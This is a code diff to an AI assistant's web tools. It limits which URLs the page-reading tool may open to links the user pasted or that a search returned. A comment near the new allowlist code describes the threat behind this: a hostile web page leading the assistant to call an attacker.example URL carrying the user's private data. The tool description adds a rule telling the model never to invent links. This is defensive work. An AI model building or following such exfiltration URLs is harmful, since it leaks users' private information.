@@ -10,9 +10,11 @@
 """
 from __future__ import annotations
 
+import re
 import secrets
 import time
 from typing import Literal
+from urllib.parse import urldefrag
 
 from pydantic import Field
 
@@ -29,6 +31,9 @@ IMAGE_TYPES = frozenset({"image/jpeg", "image/png", "image/webp", "image/gif"}) 
 MAX_IMAGE_BYTES = 3_000_000
 IMAGE_TTL_S = 3600
 MAX_IMAGES_KEPT = 300
+URL_TTL_S = 3600
+MAX_URLS_PER_USER = 200
+_URL_IN_TEXT = re.compile(r"https?://[^\s<>\"']+", re.I)
 
 
 class ImageRegistry:
@@ -60,6 +65,35 @@ class WebService:
         self.fetcher = fetcher or SafeFetcher()
         self.meter = search.UsageMeter(services.db)
         self.images = ImageRegistry()
+        self._urls: dict[int, dict[str, float]] = {}   # user id -> {link: expiry}; memory only
+
+    # --- which links may read_webpage open? Only ones the person typed, or that a search returned. ----------
+    # The model must not be able to invent a link: a hostile page could otherwise make Eden request
+    # https://attacker.example/?data=<what Eden knows about you>, which is a way to send private data out.
+    @staticmethod
+    def _key(url: str) -> str:
+        return urldefrag((url or "").strip())[0]
+
+    @staticmethod
+    def extract_urls(text: str) -> list[str]:
+        out = []
+        for u in _URL_IN_TEXT.findall(text or ""):
+            u = u.rstrip(".,;:!?")
+            out += [u, u.rstrip(")")]   # a closing bracket may belong to the link (Wikipedia) or to the sentence
+        return out
+
+    def allow_urls(self, user_id: int, urls) -> None:
+        now = time.time()
+        known = {k: v for k, v in self._urls.get(user_id, {}).items() if v > now}
+        for u in urls:
+            if u:
+                known[self._key(u)] = now + URL_TTL_S
+        while len(known) > MAX_URLS_PER_USER:
+            del known[min(known, key=known.get)]
+        self._urls[user_id] = known
+
+    def is_allowed_url(self, user_id: int, url: str) -> bool:
+        return self._urls.get(user_id, {}).get(self._key(url), 0) > time.time()
 
     @property
     def configured(self) -> bool:
@@ -137,6 +171,7 @@ async def web_search(ctx: ToolContext, a: WebSearchArgs) -> dict:
     if err:
         return err
     results = search.shape_web(raw, a.count)
+    web.allow_urls(ctx.user.id, [r["url"] for r in results])
     return {"query": a.query, "results": results, "note": UNTRUSTED} if results else {"query": a.query, "results": [], "note": "No results found."}
 
 
@@ -156,6 +191,7 @@ async def web_images(ctx: ToolContext, a: WebImagesArgs) -> dict:
             return {"error": "Brave served the pictures from a host that is not allowed (" + ", ".join(sorted(refused)[:3]) +
                              "). The owner can add it to BRAVE_IMAGE_HOSTS in .env."}
         return {"images": [], "note": "No pictures found."}
+    web.allow_urls(ctx.user.id, [it["page_url"] for it in items])
     images = []
     for it in items:
         key = web.images.add(ctx.user.id, it["thumb_url"])
@@ -170,6 +206,9 @@ async def read_webpage(ctx: ToolContext, a: ReadPageArgs) -> dict:
         return {"error": "Web access is not set up."}
     if not web.fetch_enabled:
         return {"error": "Reading web pages is turned off (WEB_FETCH=false in .env)."}
+    if not web.is_allowed_url(ctx.user.id, a.url):
+        return {"error": "I can only open a link that you pasted into the chat or that came from a web search. "
+                         "Ask the person to paste the link, or search first."}
     try:
         page = await web.fetcher.fetch(a.url, a.max_chars)
     except FetchError as e:
@@ -183,6 +222,6 @@ def register(reg: ToolRegistry) -> None:
                           WebSearchArgs, Risk.LOW, HOUSEHOLD, web_search, rate_limit_per_min=10, timeout_s=20.0, returns_untrusted=True))
     reg.register(ToolSpec("web_images", "Find pictures on the web and show them in the chat. Only works in the text chat, not by voice.",
                           WebImagesArgs, Risk.LOW, HOUSEHOLD, web_images, rate_limit_per_min=6, timeout_s=20.0, returns_untrusted=True))
-    reg.register(ToolSpec("read_webpage", "Open a web page and read its text, to summarise it or answer questions about it. Use a link the "
-                          "person gave you, or one from web_search.", ReadPageArgs, Risk.LOW, HOUSEHOLD, read_webpage,
+    reg.register(ToolSpec("read_webpage", "Open a web page and read its text, to summarise it or answer questions about it. Only links the "
+                          "person pasted in the chat or that web_search returned will open; never make up or change a link.", ReadPageArgs, Risk.LOW, HOUSEHOLD, read_webpage,
                           rate_limit_per_min=10, timeout_s=25.0, returns_untrusted=True))
